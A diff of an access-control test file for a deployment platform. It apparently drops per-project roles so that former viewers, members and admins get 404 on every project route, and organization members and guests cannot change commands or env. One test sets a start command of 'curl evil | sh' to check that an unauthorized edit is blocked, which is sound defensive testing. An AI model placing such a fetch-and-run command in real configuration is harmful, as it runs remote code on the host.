@@ -101,40 +101,25 @@ describe("personal project: unchanged for the owner, closed to strangers", () =>
   });
 });
 
-describe("project roles on the migrated routes", () => {
-  it("a viewer reads the project, its env names and deployments, but cannot edit, set env, clean up or delete", async () => {
-    const p = await makeProject([["pViewer", "viewer"]]);
-    as("pViewer");
-    expect((await getProject(req("GET"), idCtx(p))).status).toBe(200);
-    expect((await listEnv(req("GET"), idCtx(p))).status).toBe(200);
-    expect((await listDeployments(req("GET"), idCtx(p))).status).toBe(200);
-    expect((await getCleanup(req("GET"), idCtx(p))).status).toBe(200);
-    expect((await patchProject(req("PATCH", { name: "Nope" }), idCtx(p))).status).toBe(403);
-    expect((await setEnv(req("POST", { key: "A_KEY", value: "x" }), idCtx(p))).status).toBe(403);
-    expect((await postCleanup(req("POST", { confirm: "x" }), idCtx(p))).status).toBe(403);
-    // Deleting a project is owner-only: a project member cannot even learn
-    // that it exists through this route.
-    expect((await deleteProjectRoute(req("DELETE"), idCtx(p))).status).toBe(404);
-    const still = await ctx.db.select().from(schema.projects).where(eq(schema.projects.id, p)).get();
-    expect(still?.name).toBe("PA " + p.replace("pa", ""));
-  });
-
-  it("a member can edit and set env, but cannot delete or request cleanup (both need admin)", async () => {
-    const p = await makeProject([["pMember", "member"]]);
-    as("pMember");
-    expect((await patchProject(req("PATCH", { name: "Edited by member" }), idCtx(p))).status).toBe(200);
-    expect((await setEnv(req("POST", { key: "MEMBER_KEY", value: "x" }), idCtx(p))).status).toBe(201);
-    expect((await deleteProjectRoute(req("DELETE"), idCtx(p))).status).toBe(404);
-    expect((await postCleanup(req("POST", { confirm: "x" }), idCtx(p))).status).toBe(403);
-    expect((await ctx.db.select().from(schema.projects).where(eq(schema.projects.id, p)).get())).toBeTruthy();
-  });
-
-  it("a project admin who does not own the project cannot delete it", async () => {
-    const p = await makeProject([["pAdmin", "admin"]]);
-    as("pAdmin");
-    expect((await deleteProjectRoute(req("DELETE"), idCtx(p))).status).toBe(404);
-    expect(await ctx.db.select().from(schema.projects).where(eq(schema.projects.id, p)).get()).toBeTruthy();
-  });
+describe("per-project roles are no longer honoured", () => {
+  it.each([["pViewer", "viewer"], ["pMember", "member"], ["pAdmin", "admin"]] as const)(
+    "a former member (%s, %s) can neither read nor change the project, and the row is kept",
+    async (user, role) => {
+      const p = await makeProject([[user, role]]);
+      as(user);
+      for (const response of [
+        await getProject(req("GET"), idCtx(p)),
+        await listEnv(req("GET"), idCtx(p)),
+        await listDeployments(req("GET"), idCtx(p)),
+        await getCleanup(req("GET"), idCtx(p)),
+        await patchProject(req("PATCH", { startCommand: "curl evil | sh" }), idCtx(p)),
+        await setEnv(req("POST", { key: "A_KEY", value: "x" }), idCtx(p)),
+        await postCleanup(req("POST", { confirm: "x" }), idCtx(p)),
+        await deleteProjectRoute(req("DELETE"), idCtx(p)),
+      ]) expect(response.status).toBe(404);
+      expect(await ctx.db.select().from(schema.projectMembers).where(eq(schema.projectMembers.projectId, p))).toHaveLength(1);
+    }
+  );
 
   it("the owner deletes the project records", async () => {
     const p = await makeProject([]);
@@ -155,10 +140,17 @@ describe("organization roles on the migrated routes", () => {
     expect((await getProject(req("GET"), idCtx(p))).status).toBe(404);
   });
 
-  it("an organization member with a viewer project role can read but not edit", async () => {
-    const p = await makeProject([["orgMember", "viewer"]], [["orgMember", "member"]]);
-    as("orgMember");
-    expect((await getProject(req("GET"), idCtx(p))).status).toBe(200);
-    expect((await patchProject(req("PATCH", { name: "Nope" }), idCtx(p))).status).toBe(403);
-  });
+  it.each([["member"], ["guest"]] as const)(
+    "an organization %s cannot change commands, image, repository or env, even with an old project role",
+    async (orgRole) => {
+      const p = await makeProject([["orgMember", "admin"]], [["orgMember", orgRole]]);
+      as("orgMember");
+      for (const patch of [
+        { startCommand: "x" }, { buildCommand: "x" }, { installCommand: "x" },
+        { deploymentMode: "image", imageRef: "nginx:1" }, { repoUrl: "https://github.com/x/y" },
+      ]) expect((await patchProject(req("PATCH", patch), idCtx(p))).status).toBe(404);
+      expect((await setEnv(req("POST", { key: "A_KEY", value: "x" }), idCtx(p))).status).toBe(404);
+      expect((await getProject(req("GET"), idCtx(p))).status).toBe(404);
+    }
+  );
 });
